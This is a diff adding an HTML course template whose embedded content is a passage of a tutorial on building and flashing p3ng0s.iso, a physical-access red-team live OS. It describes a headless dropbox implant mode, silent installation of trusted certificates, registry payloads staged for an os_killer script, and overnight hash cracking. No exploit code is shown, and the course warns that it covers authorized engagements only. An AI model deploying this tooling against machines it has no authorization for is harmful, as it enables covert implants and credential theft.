@@ -1,0 +1,1953 @@
+<!DOCTYPE html>
+<html lang="en" data-theme="dark">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1, viewport-fit=cover">
+<title>skool — course template</title>
+<!--
+  skool — single-file course template.
+
+  HOW TO SHIP A COURSE:
+    1. copy this file to whatever-name.html
+    2. generate a course as a `const COURSE = {...}` object (schema is
+       documented inside the demo modules themselves)
+    3. paste it between the COURSE-DATA:START / COURSE-DATA:END markers
+       below, REPLACING the demo block entirely
+    4. open the file. That's it. The engine never needs touching.
+
+  The engine handles: sidebar TOC (auto-grouped), page navigation,
+  progress tracking, localStorage session memory (current page, completed
+  pages, every checkbox), light/dark mode, per-course theme hot-swap,
+  deep links, and the checklist export toolbar (Markdown / HTML / .md
+  download) that appears automatically on any page holding a checklist.
+
+  Zero network dependencies. Works from file:// offline.
+-->
+<style>
+:root {
+  --bg:       #0d1117;
+  --bg2:      #131920;
+  --bg3:      #1a2330;
+  --bg-hover: #1f2d3e;
+  --border:    #1f2d3d;
+  --text:      #c9d1d9;
+  --text-dim:  #6e7f8f;
+  --text-hi:   #e6edf3;
+  --accent:    #c9a84c;
+  --accent2:   #7d9fb5;
+  --danger:    #cc4444;
+  --success:   #3d8b5e;
+  --pre-fg:    #8bb7d4;
+  --btn-primary-fg: #000;
+  --mono: 'IBM Plex Mono', ui-monospace, 'Cascadia Mono', Menlo, Consolas, monospace;
+  --sans: 'Inter', system-ui, -apple-system, 'Segoe UI', Roboto, sans-serif;
+  color-scheme: dark;
+}
+
+html[data-theme="light"] {
+  --bg:       #f6f4ef;
+  --bg2:      #efece4;
+  --bg3:      #e6e2d7;
+  --bg-hover: #ddd8cb;
+  --border:    #d3cec1;
+  --text:      #33372e;
+  --text-dim:  #75796d;
+  --text-hi:   #1b1f16;
+  --accent:    #8a6d1f;
+  --accent2:   #4c6879;
+  --danger:    #b03a3a;
+  --success:   #2e7050;
+  --pre-fg:    #4c6879;
+  --btn-primary-fg: #fff;
+  color-scheme: light;
+}
+
+*, *::before, *::after { box-sizing: border-box; margin: 0; padding: 0; }
+
+html, body {
+  height: 100%;
+  font-family: var(--sans);
+  background: var(--bg);
+  color: var(--text);
+  font-size: 15px;
+  line-height: 1.65;
+}
+
+/* Layout */
+#app { display: flex; height: 100vh; overflow: hidden; }
+
+/* Sidebar */
+#sidebar {
+  width: 260px;
+  min-width: 260px;
+  background: var(--bg2);
+  border-right: 1px solid var(--border);
+  display: flex;
+  flex-direction: column;
+  overflow: hidden;
+}
+
+#sidebar-header {
+  padding: 20px 18px 14px;
+  border-bottom: 1px solid var(--border);
+  flex-shrink: 0;
+}
+
+#sidebar-header .label {
+  font-family: var(--mono);
+  font-size: 10px;
+  color: var(--accent);
+  letter-spacing: .08em;
+  margin-bottom: 4px;
+}
+
+#sidebar-header h1 {
+  font-size: 13px;
+  font-weight: 600;
+  color: var(--text-hi);
+  line-height: 1.4;
+}
+
+#progress-bar-wrap {
+  padding: 12px 18px;
+  border-bottom: 1px solid var(--border);
+  flex-shrink: 0;
+}
+
+#progress-bar-wrap .p-label {
+  font-family: var(--mono);
+  font-size: 10px;
+  color: var(--text-dim);
+  margin-bottom: 6px;
+  display: flex;
+  justify-content: space-between;
+}
+
+#progress-bar {
+  height: 3px;
+  background: var(--border);
+  border-radius: 2px;
+}
+
+#progress-fill {
+  height: 100%;
+  background: var(--accent);
+  border-radius: 2px;
+  transition: width .4s ease;
+  width: 0%;
+}
+
+nav {
+  flex: 1;
+  overflow-y: auto;
+  padding: 8px 0;
+  scrollbar-width: thin;
+  scrollbar-color: var(--border) transparent;
+}
+
+.nav-section-label {
+  font-family: var(--mono);
+  font-size: 9px;
+  color: var(--text-dim);
+  letter-spacing: .1em;
+  padding: 10px 18px 4px;
+}
+
+.nav-item {
+  display: flex;
+  align-items: center;
+  gap: 10px;
+  padding: 8px 18px;
+  cursor: pointer;
+  border-left: 2px solid transparent;
+  transition: background .15s, border-color .15s;
+  color: var(--text-dim);
+  font-size: 12.5px;
+  user-select: none;
+}
+
+.nav-item:hover { background: var(--bg3); color: var(--text); }
+.nav-item.active { border-left-color: var(--accent); background: var(--bg3); color: var(--text-hi); }
+.nav-item.done .nav-num { background: var(--success); color: #fff; }
+
+.nav-num {
+  font-family: var(--mono);
+  font-size: 9px;
+  min-width: 20px;
+  height: 20px;
+  border-radius: 3px;
+  background: var(--border);
+  color: var(--text-dim);
+  display: flex;
+  align-items: center;
+  justify-content: center;
+  flex-shrink: 0;
+  transition: background .2s;
+}
+
+.nav-item.active .nav-num { background: var(--accent); color: var(--btn-primary-fg); }
+
+.nav-title { line-height: 1.3; }
+
+#sidebar-footer {
+  display: flex;
+  gap: 8px;
+  padding: 10px 14px;
+  border-top: 1px solid var(--border);
+  flex-shrink: 0;
+}
+
+.mini-btn {
+  flex: 1;
+  font-family: var(--mono);
+  font-size: 10px;
+  letter-spacing: .06em;
+  padding: 6px 8px;
+  background: var(--bg3);
+  color: var(--text-dim);
+  border: 1px solid var(--border);
+  border-radius: 4px;
+  cursor: pointer;
+  transition: color .15s, border-color .15s;
+}
+
+.mini-btn:hover { color: var(--text-hi); border-color: var(--accent); }
+
+/* Main content */
+#main {
+  flex: 1;
+  overflow-y: auto;
+  scrollbar-width: thin;
+  scrollbar-color: var(--border) transparent;
+  display: flex;
+  flex-direction: column;
+}
+
+#content-area {
+  max-width: 760px;
+  width: 100%;
+  margin: 0 auto;
+  padding: 36px 32px 80px;
+}
+
+#content-area.anim { animation: fadein .18s ease; }
+@keyframes fadein { from { opacity: 0; transform: translateY(6px); } to { opacity: 1; transform: none; } }
+
+/* Module header */
+.module-eyebrow {
+  font-family: var(--mono);
+  font-size: 10px;
+  color: var(--accent);
+  letter-spacing: .06em;
+  margin-bottom: 10px;
+}
+
+.module-title {
+  font-size: 24px;
+  font-weight: 600;
+  color: var(--text-hi);
+  line-height: 1.25;
+  margin-bottom: 8px;
+}
+
+.module-subtitle {
+  font-size: 14px;
+  color: var(--text-dim);
+  margin-bottom: 28px;
+  padding-bottom: 24px;
+  border-bottom: 1px solid var(--border);
+  max-width: 600px;
+}
+
+/* Content elements */
+.section-head {
+  font-size: 13px;
+  font-weight: 600;
+  color: var(--accent);
+  font-family: var(--mono);
+  letter-spacing: .04em;
+  margin: 28px 0 12px;
+}
+
+p { margin-bottom: 14px; color: var(--text); font-size: 14px; max-width: 68ch; }
+
+.callout {
+  background: var(--bg3);
+  border-left: 3px solid var(--accent);
+  border-radius: 0 4px 4px 0;
+  padding: 14px 16px;
+  margin: 18px 0;
+  font-size: 13.5px;
+  color: var(--text-hi);
+  line-height: 1.6;
+}
+
+.callout.warn { border-left-color: var(--danger); }
+.callout.info { border-left-color: var(--accent2); }
+.callout.tip  { border-left-color: var(--success); }
+
+.callout .c-label {
+  font-family: var(--mono);
+  font-size: 9px;
+  letter-spacing: .08em;
+  color: var(--accent);
+  margin-bottom: 6px;
+}
+
+.callout.warn .c-label { color: var(--danger); }
+.callout.info .c-label { color: var(--accent2); }
+.callout.tip  .c-label { color: var(--success); }
+
+code {
+  font-family: var(--mono);
+  font-size: 12px;
+  background: var(--bg3);
+  border: 1px solid var(--border);
+  padding: 1px 5px;
+  border-radius: 3px;
+  color: var(--accent);
+}
+
+pre {
+  background: var(--bg3);
+  border: 1px solid var(--border);
+  border-radius: 4px;
+  padding: 14px 16px;
+  font-family: var(--mono);
+  font-size: 12px;
+  color: var(--pre-fg);
+  overflow-x: auto;
+  margin: 14px 0;
+  line-height: 1.7;
+}
+
+pre code { background: none; border: none; padding: 0; color: inherit; }
+
+ul, ol { padding-left: 20px; margin-bottom: 14px; }
+li { margin-bottom: 6px; font-size: 14px; color: var(--text); }
+li strong { color: var(--text-hi); }
+
+/* Expandable */
+.expand-wrap { margin: 10px 0; }
+
+.expand-trigger {
+  display: flex;
+  align-items: center;
+  gap: 10px;
+  cursor: pointer;
+  padding: 10px 14px;
+  background: var(--bg3);
+  border: 1px solid var(--border);
+  border-radius: 4px;
+  font-size: 13px;
+  color: var(--text);
+  user-select: none;
+  transition: background .15s;
+}
+
+.expand-trigger:hover { background: var(--bg-hover); }
+.expand-trigger .arrow { font-size: 10px; color: var(--text-dim); transition: transform .2s; }
+.expand-trigger.open .arrow { transform: rotate(90deg); }
+
+.expand-body {
+  display: none;
+  padding: 14px 16px;
+  background: var(--bg2);
+  border: 1px solid var(--border);
+  border-top: none;
+  border-radius: 0 0 4px 4px;
+  font-size: 13.5px;
+  line-height: 1.65;
+}
+
+.expand-body p { font-size: 13.5px; }
+.expand-body.open { display: block; }
+
+/* Checklist */
+.checklist { list-style: none; padding: 0; }
+.checklist li {
+  display: flex;
+  align-items: flex-start;
+  gap: 10px;
+  padding: 6px 0;
+  border-bottom: 1px solid var(--border);
+  font-size: 13.5px;
+}
+.checklist li:last-child { border-bottom: none; }
+.checklist input[type=checkbox] { margin-top: 3px; accent-color: var(--accent); flex-shrink: 0; cursor: pointer; }
+
+/* Checklist export toolbar (auto-inserted by the engine) */
+.export-bar {
+  display: flex;
+  align-items: center;
+  gap: 10px;
+  flex-wrap: wrap;
+  padding: 10px 12px;
+  margin: 0 0 24px;
+  background: var(--bg3);
+  border: 1px dashed var(--accent);
+  border-radius: 4px;
+}
+
+.export-bar .export-label {
+  font-family: var(--mono);
+  font-size: 9px;
+  letter-spacing: .08em;
+  color: var(--accent);
+}
+
+.export-bar .export-stat {
+  font-family: var(--mono);
+  font-size: 10px;
+  color: var(--text-dim);
+  margin-left: auto;
+}
+
+/* Table */
+table { width: 100%; border-collapse: collapse; margin: 16px 0; font-size: 13px; }
+th { background: var(--bg3); color: var(--accent); font-family: var(--mono); font-size: 10px; letter-spacing: .05em; font-weight: 500; padding: 8px 12px; text-align: left; border: 1px solid var(--border); }
+td { padding: 8px 12px; border: 1px solid var(--border); color: var(--text); vertical-align: top; }
+tr:nth-child(even) td { background: var(--bg2); }
+
+/* Tags */
+.tag {
+  display: inline-block;
+  font-family: var(--mono);
+  font-size: 9px;
+  letter-spacing: .06em;
+  padding: 2px 7px;
+  border-radius: 3px;
+  margin-right: 4px;
+  margin-bottom: 2px;
+  background: var(--bg3);
+  border: 1px solid var(--border);
+}
+.tag.red   { color: var(--danger);  border-color: var(--danger); }
+.tag.amber { color: var(--accent);   border-color: var(--accent); }
+.tag.blue  { color: var(--accent2);  border-color: var(--accent2); }
+.tag.green { color: var(--success); border-color: var(--success); }
+
+/* Nav buttons */
+.nav-actions {
+  display: flex;
+  gap: 12px;
+  margin-top: 40px;
+  padding-top: 24px;
+  border-top: 1px solid var(--border);
+}
+
+.btn {
+  padding: 8px 18px;
+  border-radius: 4px;
+  font-size: 13px;
+  font-weight: 500;
+  cursor: pointer;
+  border: 1px solid var(--border);
+  background: var(--bg3);
+  color: var(--text);
+  transition: background .15s, border-color .15s, filter .15s;
+}
+
+.btn:hover { background: var(--bg); border-color: var(--accent2); }
+.btn.primary { background: var(--accent); color: var(--btn-primary-fg); border-color: var(--accent); font-weight: 600; }
+.btn.primary:hover { background: var(--accent); filter: brightness(1.12); }
+.btn:disabled { opacity: .4; cursor: default; }
+.btn.small { padding: 4px 10px; font-size: 11px; }
+#btn-complete { flex: 1; }
+#btn-complete.is-done { background: var(--success); border-color: var(--success); color: #fff; }
+#btn-complete.is-done:hover { filter: brightness(1.1); background: var(--success); border-color: var(--success); }
+
+/* Copy modal */
+.modal-overlay {
+  position: fixed;
+  inset: 0;
+  background: rgba(0, 0, 0, .55);
+  display: flex;
+  align-items: center;
+  justify-content: center;
+  z-index: 200;
+  padding: 20px;
+}
+
+.modal-overlay[hidden] { display: none; }
+
+.modal {
+  background: var(--bg2);
+  border: 1px solid var(--border);
+  border-radius: 6px;
+  width: 100%;
+  max-width: 720px;
+  max-height: 80vh;
+  display: flex;
+  flex-direction: column;
+  padding: 16px;
+}
+
+.modal .modal-title {
+  font-family: var(--mono);
+  font-size: 11px;
+  letter-spacing: .06em;
+  color: var(--accent);
+  margin-bottom: 10px;
+}
+
+#copy-textarea {
+  width: 100%;
+  min-height: 260px;
+  flex: 1;
+  background: var(--bg);
+  color: var(--text);
+  border: 1px solid var(--border);
+  border-radius: 4px;
+  padding: 12px;
+  font-family: var(--mono);
+  font-size: 11.5px;
+  line-height: 1.6;
+  resize: vertical;
+}
+
+.modal-actions { display: flex; gap: 10px; margin-top: 12px; justify-content: flex-end; }
+
+.modal-hint {
+  font-family: var(--mono);
+  font-size: 9.5px;
+  color: var(--text-dim);
+  margin-top: 8px;
+  text-align: right;
+}
+
+/* Toast */
+#toast {
+  position: fixed;
+  right: 16px;
+  bottom: 16px;
+  background: var(--accent);
+  color: var(--bg);
+  font-family: var(--mono);
+  font-size: 11px;
+  padding: 8px 14px;
+  border-radius: 4px;
+  opacity: 0;
+  transform: translateY(6px);
+  transition: opacity .2s, transform .2s;
+  pointer-events: none;
+  z-index: 300;
+}
+
+#toast.show { opacity: 1; transform: none; }
+
+/* Mobile */
+#hamburger { display: none; }
+
+@media (max-width: 700px) {
+  #hamburger {
+    display: flex;
+    align-items: center;
+    justify-content: center;
+    position: fixed;
+    top: 12px; left: 12px;
+    width: 36px; height: 36px;
+    background: var(--bg2);
+    border: 1px solid var(--border);
+    border-radius: 4px;
+    cursor: pointer;
+    z-index: 100;
+    color: var(--text-hi);
+    font-size: 18px;
+  }
+  #sidebar { position: fixed; left: -270px; top: 0; height: 100%; z-index: 99; transition: left .2s ease; }
+  #sidebar.open { left: 0; }
+  #content-area { padding: 56px 18px 60px; }
+}
+</style>
+</head>
+<body>
+
+<button id="hamburger">☰</button>
+
+<div id="app">
+
+<aside id="sidebar">
+  <div id="sidebar-header">
+    <div class="label" id="sidebar-label">COURSE</div>
+    <h1 id="sidebar-title">skool</h1>
+  </div>
+  <div id="progress-bar-wrap">
+    <div class="p-label"><span>PROGRESS</span><span><span id="p-count">0 / 0</span> · <span id="p-pct">0%</span></span></div>
+    <div id="progress-bar"><div id="progress-fill"></div></div>
+  </div>
+  <nav id="nav"></nav>
+  <div id="sidebar-footer">
+    <button class="mini-btn" id="theme-toggle">☾ dark</button>
+    <button class="mini-btn" id="reset-btn">⟲ reset</button>
+  </div>
+</aside>
+
+<main id="main">
+  <div id="content-area"></div>
+</main>
+
+</div>
+
+<div id="copy-modal" class="modal-overlay" hidden>
+  <div class="modal">
+    <div class="modal-title" id="copy-title">Copy</div>
+    <textarea id="copy-textarea" readonly spellcheck="false"></textarea>
+    <div class="modal-actions">
+      <button class="btn" id="copy-retry">Copy</button>
+      <button class="btn primary" id="copy-close">Close</button>
+    </div>
+    <p class="modal-hint">select all: ctrl/cmd + a — copy: ctrl/cmd + c</p>
+  </div>
+</div>
+
+<!-- ================================================================
+     COURSE-DATA:START
+     This is the ONLY block a course author (human or AI) ever edits.
+     Replace everything between COURSE-DATA:START and COURSE-DATA:END
+     with the generated course. The engine below expects nothing else.
+
+     COURSE = {
+       id:     'slug',              // storage key + export filenames
+       label:  'EYEBROW',           // small label above sidebar title
+       title:  'Course Title',
+       theme:  {                    // optional, hot-swaps the palette
+         accent:  '#hex',           // primary  (buttons, nav, TOC numbers)
+         accent2: '#hex',           // secondary (info callouts, tags)
+         dark:   { accent:  '#hex', accent2: '#hex' },  // optional per-mode
+         light:  { accent:  '#hex', accent2: '#hex' }   // optional overrides
+       },
+       modules: [
+         {
+           id:      'slug',         // unique, hash-friendly (used in URL #hash)
+           section: 'GROUP LABEL',  // TOC group; consecutive same labels group
+                                    // together; omit for a plain 'CONTENT' group
+           title:   'Page Title',
+           sub:     'one-line description',        // optional
+           eyebrow: 'MODULE 00 / CUSTOM',          // optional, auto-generated
+                                                    // from index + section if omitted
+           content: `raw HTML string`              // supported classes:
+                                                    //   section-head, callout
+                                                    //   (+warn/info/tip), pre, code,
+                                                    //   table, ul/ol, tag, expand-wrap,
+                                                    //   ul.checklist (checkbox li
+                                                    //   items -> auto export toolbar)
+         }
+       ]
+     }
+
+     Rules of thumb:
+       - ids unique per module, or they get auto-suffixed
+       - checkbox state is remembered by item TEXT (djb2 hash), so lists can
+         be reordered without losing state; editing the text resets that item
+       - every ul.checklist page gets: Copy Markdown / Copy HTML /
+         Download .md buttons. Group items under a div.section-head to get
+         '## Group' headings in the export.
+       - a page can be pure checklist (the classic final page) or a mix
+       - module content is trusted HTML in a JS template literal: keep
+         literal '</' + 'script' sequences out of it
+     ================================================================ -->
+<script>
+const COURSE = {
+  id: 'p3ng0s-iso-tutorial',
+  label: 'P3NG0S.ISO',
+  title: 'p3ng0s.iso — Physical Access Red Team Platform',
+  theme: {
+    accent:  '#FF875F',
+    accent2: '#9315b7',
+    light:   { accent: '#a95539', accent2: '#7a0f97' },
+    dark:    {
+      bg:              '#2f2b2f',
+      bg2:             '#262226',
+      bg3:             '#211d21',
+      'bg-hover':      '#3a343a',
+      border:          '#3b353b',
+      text:            '#e1dfe1',
+      'text-dim':      '#9c949c',
+      'text-hi':       '#ffffff',
+      'pre-fg':        '#ff875f',
+      'btn-primary-fg': '#464146'
+    }
+  },
+  modules: [
+    {
+      id: 'what-is-p3ng0s',
+      section: 'ORIENTATION',
+      title: 'What is p3ng0s.iso?',
+      sub: 'A live Arch-based red team OS that resets at every boot and gets configured by a partition on the stick.',
+      content: `
+<p>p3ng0s.iso is a physical access red team platform built on Arch Linux. Boot it from USB, deploy a machine as a dropbox, crack hashes overnight, or run offline attacks against target machines — all from one stick. It is a security-focused <strong>live</strong> operating system collecting the author's configuration since 2014 and the common attack chains run during real engagements.</p>
+<img src="https://leosmith.wtf/rice/img/rice_scrot.png" alt="p3ng0s desktop screenshot" style="display:block;width:100%;max-width:680px;margin:14px 0;border-radius:10px;border:1px solid rgba(128,128,128,.35);">
+<p>The core idea: an operating system that <strong>resets at every boot</strong>, paired with a partition on the stick (the <strong>LOOT partition</strong>) that stores the attack modes and the configuration files those modes use. Most custom boot modes rely on having physical access to the target — this is engagement gear, not a general-purpose distribution.</p>
+
+<div class="section-head">Design philosophy</div>
+<ul>
+  <li><strong>systemd + Xorg are the backbone</strong> — boot triggers and automation are all systemd targets watching the LOOT partition. No Wayland or init-system migration is planned.</li>
+  <li><strong>Not beginner friendly, not a daily driver</strong> — there is no "create a user", "choose timezone" or "choose keyboard" step. As of April 2026 it is US-keyboard only and the timezone is unset.</li>
+  <li><strong>Nothing is cutting edge</strong> — the attacks are old, reliable and automated. That is the vision.</li>
+  <li><strong>Never install it</strong> — if you want to configure or install p3ng0s: don't. Fork the <a href="https://github.com/p3ng0s/archlive">archlive repo</a>, edit the source, and submit features as PRs.</li>
+</ul>
+
+<div class="callout warn">
+  <div class="c-label">AUTHORIZED TARGETS ONLY</div>
+  Everything in this course assumes lab machines or explicitly authorized engagements. The boot modes, os_killer and the dropbox tooling are physical-access attack tools — treat them accordingly.
+</div>
+
+<div class="callout info">
+  <div class="c-label">GO DEEPER</div>
+  The author's devlog series is the gentle introduction: <a href="https://leosmith.wtf/blog/p3ng0s-devlog-archconf.html">#1 Linux pentest automation</a>, <a href="https://leosmith.wtf/blog/p3ng0s-devlog-hashcat.html">#2 cracking hashes</a>, <a href="https://leosmith.wtf/blog/p3ng0s-devlog-dropbox.html">#3 dropbox</a> and <a href="https://leosmith.wtf/blog/p3ng0s-devlog-attackingwindows.html">#4 attacking Windows</a>.
+</div>
+`
+    },
+    {
+      id: 'loot-partition',
+      section: 'ORIENTATION',
+      title: 'The LOOT partition',
+      sub: 'The partition that configures the OS at boot: folder presence is the switch.',
+      content: `
+<p>The <strong>LOOT partition</strong> is created by the flasher right after the .iso data on the USB stick. It is the only thing that persists across boots: attack VPS information, cracking data, extracted credentials, operator configs. The rest of the OS resets every single boot.</p>
+<p>What makes it special: <strong>systemd watches it at boot and the presence of a folder switches the whole OS into that mode</strong>. Drop a <code>hashcat/</code> folder in the LOOT partition and the machine becomes an overnight cracker. Drop a <code>dropbox/</code> folder and it becomes a headless implant. No menu, no config file editing — the folder is the flag.</p>
+<img src="https://leosmith.wtf/rice/img/ascii_art.png" alt="USB disk structure after flashing" style="display:block;width:100%;max-width:680px;margin:14px 0;border-radius:10px;border:1px solid rgba(128,128,128,.35);">
+
+<div class="section-head">Boot modes at a glance</div>
+<table>
+  <thead><tr><th>LOOT folder</th><th>What happens at boot</th></tr></thead>
+  <tbody>
+    <tr><td><code>hashcat/</code></td><td>Boot halts, services are disabled, the system isolates into an overnight cracking rig</td></tr>
+    <tr><td><code>dropbox/</code></td><td>No login prompt — headless implant reachable only over the VPN through ssh</td></tr>
+    <tr><td><code>certs/</code></td><td>All <code>.cer</code> files are installed as trusted certificates, once, silently</td></tr>
+    <tr><td><code>reg/</code></td><td>Registry payloads staged for <code>os_killer.sh</code> to run against target hives</td></tr>
+    <tr><td><em>none of these</em></td><td>Normal live boot: GUI or os_killer from the tty dialog</td></tr>
+  </tbody>
+</table>
+
+<div class="callout warn">
+  <div class="c-label">ENCRYPT IT</div>
+  When the flasher asks, take the encrypted route. Yes, you will type the password at every boot — but this partition is where all your operational data lives (VPS info, cracking data, extracted creds). Plaintext LOOT on a stick you plug into client networks is an incident report waiting to happen.
+</div>
+
+<div class="callout tip">
+  <div class="c-label">DEBUG CONVENTION</div>
+  Every boot mode supports the same trick: <code>touch loot/&lt;mode&gt;/debug</code> and you get a shell before the mode's script takes over. Each mode also writes a <code>debug.log</code> with the full command history so you can read what happened overnight — or why nothing did.
+</div>
+`
+    },
+    {
+      id: 'building-the-iso',
+      section: 'BUILDING',
+      title: 'Building the .iso',
+      sub: 'No prebuilt downloads — password, wallpaper, drivers and tools are all decided at build time.',
+      content: `
+<p>There is no prebuilt .iso to download, on purpose. The live-user password, the wallpaper, whether the LOOT partition is fetched online, GPU drivers and the pre-installed toolset are all decided at <strong>build time</strong>. Expect the following results:</p>
+<table>
+  <thead><tr><th>Build selection</th><th>Approx. size</th></tr></thead>
+  <tbody>
+    <tr><td>Every GPU driver (AMD, nvidia, intel), every tool, qemu + docker support</td><td>&gt;25 GB</td></tr>
+    <tr><td>Intel + AMD support, default tools</td><td>~15 GB</td></tr>
+    <tr><td>Intel support, minimal tools</td><td>~7 GB</td></tr>
+  </tbody>
+</table>
+
+<div class="section-head">Prerequisites</div>
+<p>The build expects an Arch Linux host (the <code>mkarchiso</code> dependency is Arch-specific — other distros can build through Docker, see the next module). Install the dependencies:</p>
+<pre>
+pacman --noconfirm -S fakeroot debugedit sudo dialog rsync patch diffutils pv make gcc cmake extra-cmake-modules libx11 libxft libxinerama archiso pkgconf git imlib2 i3lock imagemagick xautomation cowsay fortune-mod lolcat figlet doge xclip zathura man java-runtime-common libxss libxtst libxfixes libxdamage libxcomposite imake python python-gitpython gtk-doc gobject-introspection glib2-devel nim nimble base-devel glfw-x11 glu jq git exfatprogs cryptsetup device-mapper parted dosfstools util-linux
+</pre>
+
+<div class="section-head">The build</div>
+<pre>
+git clone https://github.com/p3ng0s/archlive
+cd archlive
+./build.sh
+</pre>
+<p>Then answer the prompts, in order:</p>
+<ul>
+  <li><strong>Upstream diff</strong> — the script diffs the upstream archiso releng config against the p3ng0s edits so upstream breakage gets caught early. Review, press enter if it looks good.</li>
+  <li><strong>Wallpaper</strong> — pick from the collection in <code>./overlay/airootfs/etc/p3ng0s/wallpaper/</code>. Add your own there; the default is <code>default.png</code>.</li>
+  <li><strong>GPU support</strong> — pick the <em>least</em> support that covers your hardware. GPU drivers only matter for hashcat mode, and every extra driver grows the .iso (and the build time) painfully.</li>
+  <li><strong>Live-user / root password</strong> — yes, they share the same password, by design.</li>
+  <li><strong>Online loot</strong> — headless deployments can fetch <code>loot.tar.xz</code> from a server instead of from the stick. Most people type nothing here.</li>
+</ul>
+<img src="https://leosmith.wtf/rice/img/build_gpu.png" alt="GPU support selection prompt" style="display:block;width:100%;max-width:680px;margin:14px 0;border-radius:10px;border:1px solid rgba(128,128,128,.35);">
+<img src="https://leosmith.wtf/rice/img/build_password.png" alt="Password prompt" style="display:block;width:100%;max-width:680px;margin:14px 0;border-radius:10px;border:1px solid rgba(128,128,128,.35);">
+
+<div class="section-head">The online loot curl command</div>
+<p>The online loot is fetched by evaluating a curl command with <code>-o /tmp/loot.tar.xz</code> appended. Test your command locally first, without the <code>-o</code>:</p>
+<pre>
+curl 'http://127.0.0.1/loot.tar.xz' -H 'Authorization: Basic base64Auth==' -k
+</pre>
+
+<div class="callout info">
+  <div class="c-label">TIMING</div>
+  The build compiles all the AUR packages and custom suckless forks the project needs. You will get a notification when packages finish, type your sudo password, and then the .iso builds for roughly an hour. Touch grass.
+</div>
+`
+    },
+    {
+      id: 'custom-builds',
+      section: 'BUILDING',
+      title: 'Custom builds: operators, configs, tools',
+      sub: 'Team operator profiles, shared dotfiles, custom toolsets and the Docker build path.',
+      content: `
+<p>The build script takes options to tailor the .iso before it exists. <code>./build.sh -h</code> gives the full list; the important ones:</p>
+<img src="https://leosmith.wtf/rice/img/build_help.png" alt="build.sh help output" style="display:block;width:100%;max-width:680px;margin:14px 0;border-radius:10px;border:1px solid rgba(128,128,128,.35);">
+<table>
+  <thead><tr><th>Flag</th><th>What it does</th></tr></thead>
+  <tbody>
+    <tr><td><code>-a</code></td><td>Support everything — every driver, every tool. Makes a giant .iso; don't</td></tr>
+    <tr><td><code>-o</code></td><td>Add multiple operator accounts (team members)</td></tr>
+    <tr><td><code>-u</code></td><td>Update <code>/etc/skel</code> from a hosted <code>backup.tar.xz</code></td></tr>
+    <tr><td><code>-g</code></td><td>Provide a custom git-appocalypse tools .json</td></tr>
+    <tr><td><code>-b</code> / <code>-p</code></td><td>Build only / packages only</td></tr>
+    <tr><td><code>-c</code></td><td>Clean all temp and build folders</td></tr>
+    <tr><td><code>-f</code></td><td>Flash a USB stick (next module)</td></tr>
+  </tbody>
+</table>
+
+<div class="section-head">Extra operators (-o)</div>
+<p>The default operator is <code>p4p1-live</code>. When multiple team members will ssh into the .iso, give each a profile. Operators <strong>have no credentials</strong> — they can only log in via <code>~/.ssh/authorized_keys</code>. Each operator provides a <code>.tar.xz</code> organized like so:</p>
+<pre>
+├── .ssh
+│   └── authorized_keys
+├── .tmux.conf
+└── .zshrc
+</pre>
+<p>Operator shells are bash or zsh, extracted at build time into <code>overlay/airootfs/home/$OPERATOR_NAME</code>. They share the p4p1-live groups — full admin with <code>NOPASSWD</code> sudo. At build time:</p>
+<pre>
+./build.sh -o jakob:/home/backup.tar.xz,leo:/home/backup.tar.xz
+</pre>
+
+<div class="section-head">Custom config (-u) and custom tools (-g)</div>
+<p>A hosted <code>.tar.xz</code> of dotfiles (vimrc, bashrc, <code>.config</code> extras) lands in <code>/etc/skel</code>, so every account gets it unless an operator profile overrides it:</p>
+<pre>
+./build.sh -u https://example.com/backup.tar.xz
+</pre>
+<p>Custom pre-installed tools go through a git-appocalypse .json (see the git-appocalypse module) — and repo packages can be added by editing <code>overlay/packages.x86_64</code>:</p>
+<pre>
+./build.sh -g /tmp/tools.json
+</pre>
+
+<div class="section-head">Docker build</div>
+<p>Not on Arch, or don't want the dependency sprawl? Build (and even flash) through the provided container:</p>
+<pre>
+sudo docker build --no-cache -t p3ng0s-builder .
+sudo docker run --rm --privileged -it p3ng0s-builder
+</pre>
+<pre>
+sudo docker run --rm --privileged -it p3ng0s-builder sh /build.sh -f
+</pre>
+
+<div class="callout tip">
+  <div class="c-label">BUG REPORTS</div>
+  Docker build issues? Open a ticket on the repo with the details — it's a one-maintainer project and issues get fixed on weekends.
+</div>
+`
+    },
+    {
+      id: 'flashing',
+      section: 'BUILDING',
+      title: 'Flashing the stick',
+      sub: 'build.sh -f: one prompt-driven flash that also lays down the LOOT partition.',
+      content: `
+<p>The finished .iso lands in <code>./out/</code>. Plug in the USB stick and run the flasher:</p>
+<pre>
+sudo ./build.sh -f
+</pre>
+<p>Two prompts: pick the USB stick, pick the .iso. The script writes the image, then <strong>creates a partition right after the .iso data — that partition becomes the LOOT partition</strong>.</p>
+<img src="https://leosmith.wtf/rice/img/flash_usbselect.png" alt="USB and iso selection prompts" style="display:block;width:100%;max-width:680px;margin:14px 0;border-radius:10px;border:1px solid rgba(128,128,128,.35);">
+
+<div class="callout warn">
+  <div class="c-label">THIS WIPES THE STICK</div>
+  Flashing deletes everything on the target USB. Double-check which device you selected before pressing enter.
+</div>
+
+<div class="section-head">Encrypt the LOOT partition</div>
+<p>The flasher offers an encrypted or unencrypted LOOT route. Encrypted means typing the password at every boot of the .iso — the password is deliberately never stored in cleartext on the stick. Since this partition holds all operational data (VPS info, cracking data, extracted creds), take the encrypted route.</p>
+<img src="https://leosmith.wtf/rice/img/flash_encryption.png" alt="Loot partition encryption prompt" style="display:block;width:100%;max-width:680px;margin:14px 0;border-radius:10px;border:1px solid rgba(128,128,128,.35);">
+
+<div class="callout info">
+  <div class="c-label">HEADLESS ALTERNATIVE</div>
+  If you won't be flashing the stick yourself — think deployments where the loot lives on your server — skip the physical LOOT and use the online loot option from the build prompts instead. Same partition semantics, downloaded at boot over the curl command you provided.
+</div>
+`
+    },
+    {
+      id: 'hashcat-mode',
+      section: 'BOOT MODES',
+      title: 'Hashcat mode',
+      sub: 'Plug-and-crack: an isolated overnight cracking rig that shuts the machine down when it finishes.',
+      content: `
+<p>Drop a <code>hashcat/</code> folder in the LOOT partition and the stick becomes a dedicated cracking rig. Boot it on any GPU-bearing box — the author's use case is a Steam Deck and a Beelink Ser 5 Pro, both AMD — and let it run overnight. The machine isolates into cracking: nonessential services are disabled on the tty, hashcat gets the whole machine, and when the work is done the computer shuts itself off. Wake up, read the cracked hashes.</p>
